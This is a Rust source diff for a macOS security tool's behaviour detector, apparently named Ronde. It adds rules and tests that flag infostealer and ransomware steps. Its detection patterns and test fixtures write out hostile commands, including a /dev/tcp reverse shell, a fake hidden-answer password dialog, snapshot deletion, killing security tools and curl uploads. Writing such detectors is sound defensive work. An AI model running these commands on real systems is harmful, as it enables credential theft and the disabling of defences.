@@ -1,13 +1,19 @@
 //! Judges what a program does when it starts, whoever made it. This needs no list of known malware.
 //!
 //! The rules describe the steps of today's Mac thieves: ask for the password in a false window,
-//! check it, empty the browsers and the keychain, then send everything away.
+//! check it, empty the browsers and the keychain, then send everything away. An act that may be honest
+//! is only reported. Several of them in one script are an attack.
+use super::programs::is_odd_place;
 use super::{Report, Scene, counted, joined};
 use crate::incident::Kind;
 use crate::mac::{self, Signature};
+use crate::network::is_internet;
 use crate::round::Severity;
+use crate::sites::hosts_in;
 use crate::text::{Both, both};
 use serde::{Deserialize, Serialize};
+use std::collections::HashSet;
+use std::net::IpAddr;
 use std::path::{Path, PathBuf};
 
 pub const NAME: &str = "behaviour";
@@ -44,6 +50,20 @@ pub enum Behaviour {
     OddTalker,
     /// A program the owner blocked was started.
     Blocked,
+    /// A program opened a trap: passwords that do not exist, in an app this Mac does not have.
+    Trap,
+    /// A command fetches something from a site known for attacks.
+    KnownSite,
+    /// A command deletes or stops the copies that macOS keeps.
+    BackupLoss,
+    /// Several doubtful acts in a row.
+    Chain,
+    /// A command takes away the mark that makes macOS check a downloaded program.
+    MarkRemoval,
+    /// A command fetches something from a bare number instead of a named site.
+    BareAddress,
+    /// A command sends a file away.
+    Upload,
 }
 
 impl Behaviour {
@@ -53,10 +73,17 @@ impl Behaviour {
             | Behaviour::Injection
             | Behaviour::Certificate
             | Behaviour::HiddenStart
+            | Behaviour::BackupLoss
             | Behaviour::PermissionTheft => Severity::Review,
             Behaviour::Blocked | Behaviour::OddTalker => Severity::Info,
+            _ if self.is_minor() => Severity::Info,
             _ => Severity::Urgent,
         }
+    }
+
+    /// Too common to be reported alone. It only counts beside something else.
+    pub fn is_minor(self) -> bool {
+        matches!(self, Behaviour::MarkRemoval | Behaviour::BareAddress | Behaviour::Upload)
     }
 
     /// The others may also be honest, so they are only reported.
@@ -67,7 +94,12 @@ impl Behaviour {
     pub fn is_about_passwords(self) -> bool {
         matches!(
             self,
-            Behaviour::FakePassword | Behaviour::PasswordGuess | Behaviour::KeychainTheft | Behaviour::SecretTheft
+            Behaviour::FakePassword
+                | Behaviour::PasswordGuess
+                | Behaviour::KeychainTheft
+                | Behaviour::SecretTheft
+                | Behaviour::Trap
+                | Behaviour::Chain
         )
     }
 
@@ -86,7 +118,12 @@ impl Behaviour {
             Behaviour::PermissionTheft => "T1005",
             Behaviour::DefenceOff => "T1553.001",
             Behaviour::KnownServer | Behaviour::OddTalker => "T1071",
-            Behaviour::Blocked => return None,
+            Behaviour::Trap => "T1555.003",
+            Behaviour::KnownSite | Behaviour::BareAddress => "T1105",
+            Behaviour::BackupLoss => "T1490",
+            Behaviour::MarkRemoval => "T1553.001",
+            Behaviour::Upload => "T1041",
+            Behaviour::Blocked | Behaviour::Chain => return None,
         })
     }
 
@@ -121,15 +158,34 @@ impl Behaviour {
             Behaviour::KnownServer => {
                 both("A program talks to a dangerous server", "Un programme parle à un serveur dangereux")
             }
-            Behaviour::DefenceOff => {
-                both("A protection of macOS is being turned off", "Une protection de macOS est en train d'être coupée")
-            }
+            Behaviour::DefenceOff => both(
+                "A protection of this Mac is being turned off",
+                "Une protection de ce Mac est en train d'être coupée",
+            ),
             Behaviour::OddTalker => {
                 both("An anonymous program uses the internet", "Un programme anonyme utilise internet")
             }
             Behaviour::Blocked => {
                 both("A program you blocked was paused", "Un programme que vous bloquez a été mis en pause")
             }
+            Behaviour::Trap => {
+                both("A program fell into a password trap", "Un programme est tombé dans un piège à mots de passe")
+            }
+            Behaviour::KnownSite => {
+                both("A command contacts a dangerous site", "Une commande contacte un site dangereux")
+            }
+            Behaviour::BackupLoss => {
+                both("Backup copies are being deleted or stopped", "Des sauvegardes sont supprimées ou arrêtées")
+            }
+            Behaviour::Chain => both("Several suspicious acts in a row", "Plusieurs gestes suspects à la suite"),
+            Behaviour::MarkRemoval => both(
+                "A command hides a file from macOS checks",
+                "Une commande soustrait un fichier aux contrôles de macOS",
+            ),
+            Behaviour::BareAddress => {
+                both("A command contacts a site without a name", "Une commande contacte un site sans nom")
+            }
+            Behaviour::Upload => both("A command sends a file away", "Une commande envoie un fichier"),
         }
     }
 
@@ -180,8 +236,8 @@ impl Behaviour {
                 "macOS garde dans ce fichier quelles apps peuvent utiliser la caméra, le micro ou vos documents. Les logiciels malveillants le lisent ou le modifient pour se servir.",
             ),
             Behaviour::KnownServer => both(
-                "The address is on a list of servers used by attackers. It is a list that you added yourself.",
-                "L'adresse est sur une liste de serveurs utilisés par des attaquants. C'est une liste que vous avez ajoutée vous-même.",
+                "The address is on a list of servers used by attackers: the public list Ronde keeps up to date, or one you added.",
+                "L'adresse est sur une liste de serveurs utilisés par des attaquants : la liste publique que Ronde tient à jour, ou une liste que vous avez ajoutée.",
             ),
             Behaviour::DefenceOff => both(
                 "Malware weakens the Mac before going further. Some guides also ask for this to install an app: it is rarely a good idea.",
@@ -195,40 +251,160 @@ impl Behaviour {
                 "You asked Ronde to block it. It is paused each time it starts, so it can neither work nor use the internet.",
                 "Vous avez demandé à Ronde de le bloquer. Il est mis en pause à chaque démarrage : il ne peut ni travailler ni utiliser internet.",
             ),
+            Behaviour::Trap => both(
+                "Ronde keeps empty traps where thieves look for passwords and wallets, under the name of apps you do not have. No honest program has a reason to open them. This one did: it may have looked into your real apps too.",
+                "Ronde pose des pièges vides là où les voleurs cherchent les mots de passe et les portefeuilles, au nom d'apps que vous n'avez pas. Aucun programme honnête n'a de raison de les ouvrir. Celui-ci l'a fait : il a peut-être aussi fouillé vos vraies apps.",
+            ),
+            Behaviour::KnownSite => both(
+                "This site is on a public list of sites used to spread malware or to steal data.",
+                "Ce site est sur une liste publique de sites qui répandent des logiciels malveillants ou volent des données.",
+            ),
+            Behaviour::BackupLoss => both(
+                "Ransomware deletes the copies macOS keeps before it locks your documents. Some cleaning tools delete them too, to free space.",
+                "Un rançongiciel supprime les copies que garde macOS avant de verrouiller vos documents. Certains outils de nettoyage les suppriment aussi, pour gagner de la place.",
+            ),
+            Behaviour::Chain => both(
+                "Each of these acts can be honest alone. Done one after the other by the same script, they look like an attack.",
+                "Chacun de ces gestes peut être honnête tout seul. Faits l'un après l'autre par le même script, ils ressemblent à une attaque.",
+            ),
+            Behaviour::MarkRemoval => both(
+                "macOS marks what you download, and checks it when it opens. Without the mark, it checks nothing.",
+                "macOS marque ce que vous téléchargez, et le contrôle à l'ouverture. Sans cette marque, il ne contrôle rien.",
+            ),
+            Behaviour::BareAddress => both(
+                "Honest sites have a name. Attackers often use only a number, which costs nothing and changes fast.",
+                "Les sites honnêtes ont un nom. Les attaquants n'utilisent souvent qu'un numéro, gratuit et vite remplacé.",
+            ),
+            Behaviour::Upload => both(
+                "A file of this Mac is sent to another computer.",
+                "Un fichier de ce Mac est envoyé vers un autre ordinateur.",
+            ),
         }
     }
 }
 
 /// Judges a command line, just after the program started.
-pub fn judge_command(program: &Path, arguments: &[String]) -> Option<Behaviour> {
+pub fn judge_command(program: &Path, arguments: &[String], home: &Path) -> Option<Behaviour> {
     /// Longer texts are programs of their own, which may merely mention these words.
     const LONGEST_COMMAND: usize = 4_000;
     let name = program.file_name()?.to_string_lossy();
     let text = arguments.join(" ").to_lowercase();
     let has = |words: &str| text.contains(words);
+    if fetches(program) {
+        return judge_transfer(arguments);
+    }
     if !mac::is_sealed(program) {
         // The other rules are for the tools of macOS: elsewhere, the same words may be honest.
         let mines = arguments.iter().any(|argument| argument.starts_with("stratum+"));
         return mines.then_some(Behaviour::Miner);
     }
     let first = arguments.first().map(String::as_str).unwrap_or_default();
+    let is_any = |words: &[&str]| words.contains(&first);
+    let in_odd_place = || arguments.iter().any(|argument| is_odd_place(Path::new(argument), home));
     match name.as_ref() {
+        // In the two languages of Apple's scripts.
         "osascript" if has("display dialog") && has("hidden answer") => Some(Behaviour::FakePassword),
+        "osascript" if has("displaydialog") && has("hiddenanswer") => Some(Behaviour::FakePassword),
         "dscl" if has("-authonly") => Some(Behaviour::PasswordGuess),
         "security" if first == "dump-keychain" => Some(Behaviour::KeychainTheft),
         "security" if first.starts_with("find-") && has("safe storage") => Some(Behaviour::KeychainTheft),
         "spctl" if has("--master-disable") || has("--global-disable") => Some(Behaviour::DefenceOff),
         "csrutil" if first == "disable" => Some(Behaviour::DefenceOff),
+        "killall" | "pkill" if names_a_guard(&text) => Some(Behaviour::DefenceOff),
+        "launchctl" if is_any(&["bootout", "unload", "remove", "disable", "kill"]) && names_a_guard(&text) => {
+            Some(Behaviour::DefenceOff)
+        }
         "security" if first == "add-trusted-cert" => Some(Behaviour::Certificate),
         "osascript" if has("system events") && has("make") && has("login item") => Some(Behaviour::HiddenStart),
         "defaults" if first == "write" && (has("loginhook") || has("logouthook")) => Some(Behaviour::HiddenStart),
+        "launchctl" if first == "submit" => Some(Behaviour::HiddenStart),
+        "launchctl" if is_any(&["load", "bootstrap"]) && in_odd_place() => Some(Behaviour::HiddenStart),
+        "crontab" if first == "-" || in_odd_place() => Some(Behaviour::HiddenStart),
+        "tmutil" if is_any(&["deletelocalsnapshots", "delete", "disable"]) => Some(Behaviour::BackupLoss),
+        "diskutil" if first == "apfs" && has("deletesnapshot") => Some(Behaviour::BackupLoss),
         "sqlite3" | "cp" | "ditto" | "cat" if has("com.apple.tcc/tcc.db") => Some(Behaviour::PermissionTheft),
+        "xattr" if removes_mark(arguments) && in_odd_place() => Some(Behaviour::MarkRemoval),
         "sh" | "bash" if text.len() < LONGEST_COMMAND && lends_a_shell(&text) => Some(Behaviour::RemoteControl),
         "sh" | "bash" | "zsh" | "dash" if text.len() < LONGEST_COMMAND && runs_hidden_code(&text) => {
             Some(Behaviour::HiddenCode)
         }
         _ => None,
     }
+}
+
+/// Tools that bring files from the internet, or send them.
+pub fn fetches(program: &Path) -> bool {
+    ["curl", "wget", "nscurl"].iter().any(|tool| program.file_name().is_some_and(|name| name == *tool))
+}
+
+fn judge_transfer(arguments: &[String]) -> Option<Behaviour> {
+    let sends = |argument: &String| {
+        argument.starts_with('@') || argument.contains("=@") || argument == "-T" || argument == "--upload-file"
+    };
+    if arguments.iter().any(sends) {
+        return Some(Behaviour::Upload);
+    }
+    let hosts = hosts_in(arguments.join("\n").as_bytes());
+    let is_bare = |host: &String| host.parse::<IpAddr>().is_ok_and(is_internet);
+    hosts.iter().any(is_bare).then_some(Behaviour::BareAddress)
+}
+
+/// Tools that protect this Mac beside macOS.
+fn names_a_guard(text: &str) -> bool {
+    ["ronde", "lulu", "xprotect", "blockblock", "objective-see", "little snitch", "santa", "malwarebytes", "clamd"]
+        .iter()
+        .any(|guard| text.contains(guard))
+}
+
+/// `-c` takes every mark away, `-d` the one that is named.
+fn removes_mark(arguments: &[String]) -> bool {
+    let has_flag = |flag: char| {
+        arguments
+            .iter()
+            .any(|argument| argument.starts_with('-') && !argument.starts_with("--") && argument.contains(flag))
+    };
+    has_flag('c') || (has_flag('d') && arguments.iter().any(|argument| argument == "com.apple.quarantine"))
+}
+
+/// One end of a pipe between two programs: `base64 -d | bash`.
+#[derive(Clone, Copy, Debug, PartialEq, Eq, Hash)]
+pub enum Pipe {
+    /// Turns scrambled text into a command.
+    Decoder,
+    /// Runs whatever comes, without showing it.
+    Runner,
+}
+
+pub fn pipe_of(program: &Path, arguments: &[String]) -> Option<Pipe> {
+    if !mac::is_sealed(program) {
+        return None;
+    }
+    let is_any = |flags: &[&str]| arguments.iter().any(|argument| flags.contains(&argument.as_str()));
+    match program.file_name()?.to_str()? {
+        "base64" if is_any(&["-d", "-D", "--decode"]) => Some(Pipe::Decoder),
+        "xxd" if is_any(&["-r"]) => Some(Pipe::Decoder),
+        "openssl" if is_any(&["enc", "base64"]) && is_any(&["-d"]) => Some(Pipe::Decoder),
+        // A login shell is the one its owner types in.
+        "sh" | "bash" | "zsh" | "osascript" if arguments.iter().all(|argument| argument == "-s" || argument == "-") => {
+            Some(Pipe::Runner)
+        }
+        _ => None,
+    }
+}
+
+pub fn runs_piped_code(pipes: &HashSet<Pipe>) -> bool {
+    pipes.contains(&Pipe::Decoder) && pipes.contains(&Pipe::Runner)
+}
+
+/// Programs that run the script they are given as a file.
+pub fn is_script_reader(program: &Path) -> bool {
+    program == Path::new("/usr/bin/osascript")
+}
+
+/// Two acts that would each be reported, or hidden code with anything beside it.
+pub fn is_attack(acts: &[Behaviour]) -> bool {
+    let serious = acts.iter().filter(|act| !act.is_minor()).count();
+    serious >= 2 || (acts.contains(&Behaviour::HiddenCode) && acts.len() >= 2)
 }
 
 /// True when a shell takes its orders from another computer. Asking whether a port answers uses the same
@@ -323,10 +499,15 @@ pub fn is_theft(owners: &[&str]) -> bool {
     owners.len() >= 2 && owners.iter().any(|owner| !KEYS.contains(owner))
 }
 
+/// A part of macOS that works by itself, not a tool that anybody can call.
+pub fn is_service(program: &Path) -> bool {
+    let is_tool = ["/bin", "/usr/bin", "/usr/sbin"].iter().any(|folder| program.starts_with(folder));
+    mac::is_sealed(program) && !is_tool
+}
+
 /// Programs that may open the secrets of others: macOS itself, and an app reading its own.
 pub fn may_read(program: &Path, owner: &str) -> bool {
-    let is_tool = ["/bin", "/usr/bin", "/usr/sbin"].iter().any(|folder| program.starts_with(folder));
-    (mac::is_sealed(program) && !is_tool) || program.to_string_lossy().contains(&format!("/{owner}"))
+    is_service(program) || program.to_string_lossy().contains(&format!("/{owner}"))
 }
 
 /// An app Apple knows, such as another browser importing your bookmarks, is reported but not paused.
@@ -373,7 +554,11 @@ mod tests {
     use super::*;
 
     fn judged(program: &str, arguments: &[&str]) -> Option<Behaviour> {
-        judge_command(Path::new(program), &arguments.iter().map(|text| (*text).to_owned()).collect::<Vec<_>>())
+        judge_command(Path::new(program), &owned(arguments), Path::new("/Users/a"))
+    }
+
+    fn owned(arguments: &[&str]) -> Vec<String> {
+        arguments.iter().map(|text| (*text).to_owned()).collect()
     }
 
     #[test]
@@ -396,6 +581,37 @@ mod tests {
         assert_eq!(judged("/usr/bin/security", &["add-trusted-cert", "-d", "x.cer"]), Some(Behaviour::Certificate));
         let permissions = "/Users/a/Library/Application Support/com.apple.TCC/TCC.db";
         assert_eq!(judged("/usr/bin/sqlite3", &[permissions, ".dump"]), Some(Behaviour::PermissionTheft));
+        let window = "app.displayDialog('macOS', {defaultAnswer: '', hiddenAnswer: true})";
+        assert_eq!(judged("/usr/bin/osascript", &["-l", "JavaScript", "-e", window]), Some(Behaviour::FakePassword));
+        assert_eq!(judged("/usr/bin/pkill", &["-f", "LuLu"]), Some(Behaviour::DefenceOff));
+        let guard = "gui/501/com.objective-see.blockblock";
+        assert_eq!(judged("/bin/launchctl", &["bootout", guard]), Some(Behaviour::DefenceOff));
+        assert_eq!(judged("/bin/launchctl", &["load", "/tmp/.x/a.plist"]), Some(Behaviour::HiddenStart));
+        assert_eq!(judged("/usr/bin/crontab", &["-"]), Some(Behaviour::HiddenStart));
+        assert_eq!(judged("/usr/bin/tmutil", &["deletelocalsnapshots", "/"]), Some(Behaviour::BackupLoss));
+        assert_eq!(judged("/usr/bin/xattr", &["-cr", "/tmp/a.app"]), Some(Behaviour::MarkRemoval));
+        let mark = ["-d", "com.apple.quarantine", "/Users/Shared/a"];
+        assert_eq!(judged("/usr/bin/xattr", &mark), Some(Behaviour::MarkRemoval));
+        assert_eq!(judged("/usr/bin/curl", &["-s", "http://203.0.113.7:8080/x"]), Some(Behaviour::BareAddress));
+        assert_eq!(judged("/usr/bin/curl", &["-F", "f=@/tmp/out.zip", "https://a.example"]), Some(Behaviour::Upload));
+    }
+
+    #[test]
+    fn several_acts_make_an_attack() {
+        use Behaviour::{BareAddress, DefenceOff, HiddenCode, HiddenStart, MarkRemoval, Upload};
+        for acts in [&[DefenceOff, HiddenStart][..], &[HiddenCode, Upload], &[BareAddress, HiddenCode]] {
+            assert!(is_attack(acts), "{acts:?}");
+        }
+        // What an honest installer may do.
+        for acts in
+            [&[HiddenStart][..], &[HiddenCode], &[MarkRemoval, HiddenStart], &[Upload, BareAddress, MarkRemoval]]
+        {
+            assert!(!is_attack(acts), "{acts:?}");
+        }
+        let pipe = |program: &str, arguments: &[&str]| pipe_of(Path::new(program), &owned(arguments));
+        assert_eq!(pipe("/usr/bin/base64", &["-D"]), Some(Pipe::Decoder));
+        assert_eq!((pipe("/bin/bash", &[]), pipe("/bin/zsh", &["-s"])), (Some(Pipe::Runner), Some(Pipe::Runner)));
+        assert_eq!((pipe("/bin/bash", &["build.sh"]), pipe("/usr/bin/base64", &["a.png"])), (None, None));
     }
 
     #[test]
@@ -413,6 +629,15 @@ mod tests {
             ("/bin/zsh", vec!["-c", "echo 'bash -i >& /dev/tcp/203.0.113.7/4444 0>&1' > notes.txt"]),
             ("/bin/sh", vec!["-c", "ls | sh -s; echo aGk= | base64 -d > file"]),
             ("/usr/bin/grep", vec!["-r", "display dialog hidden answer"]),
+            ("/usr/bin/curl", vec!["-o", "a.zip", "https://github.com/a/b.zip"]),
+            ("/usr/bin/curl", vec!["http://127.0.0.1:3000/health"]),
+            ("/usr/bin/curl", vec!["http://192.168.1.4/health"]),
+            ("/usr/bin/xattr", vec!["-cr", "/Users/a/dev/app/build/My.app"]),
+            ("/usr/bin/xattr", vec!["-l", "/tmp/a"]),
+            ("/bin/launchctl", vec!["load", "/Users/a/Library/LaunchAgents/homebrew.mxcl.redis.plist"]),
+            ("/usr/bin/crontab", vec!["-l"]),
+            ("/usr/bin/tmutil", vec!["listlocalsnapshots", "/"]),
+            ("/usr/bin/killall", vec!["Dock"]),
             ("/opt/homebrew/bin/osascript", vec!["display dialog hidden answer"]),
         ] {
             assert_eq!(judged(program, &arguments), None, "{program} {arguments:?}");
